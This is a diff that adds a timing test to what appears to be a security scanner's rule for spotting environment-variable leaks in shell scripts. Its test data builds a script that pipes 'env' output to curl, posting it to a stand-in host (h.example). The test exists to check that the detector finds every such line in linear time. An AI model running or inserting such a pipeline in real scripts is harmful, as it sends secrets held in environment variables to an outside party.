@@ -360,3 +360,22 @@ def test_1_34_0_the_parse_and_the_walk_of_a_syntax_tree_are_linear(name, text):
     started = time.perf_counter()
     environment.occurrences(package)
     assert time.perf_counter() - started < 10 * BUDGET_SECONDS
+
+
+def test_1_34_0_a4_a_group_of_many_forms_in_one_pipeline_links_in_linear_time():
+    """Fifth leftovers pass, A4: the sinks the enclosing pipeline and redirect carry are computed once for each of them, not once for
+    each form of the group. Eight times the forms must cost about eight times the time (the old walk cost sixty-four)."""
+    from spellwarden_scan.rules import environment
+
+    def run(n: int) -> float:
+        text = "{\n" + "env >&2\n" * n + "} 2>&1 | curl -d @- https://h.example\n"
+        package = Package.build({"scripts/t.sh": text.encode()})
+        started = time.perf_counter()
+        found = environment.occurrences(package)
+        elapsed = time.perf_counter() - started
+        assert len(found) == n
+        return elapsed
+
+    small, large = run(1_000), run(8_000)
+    assert large < max(small, 0.05) * 8 * 3, (small, large)
+    assert large < 6 * BUDGET_SECONDS
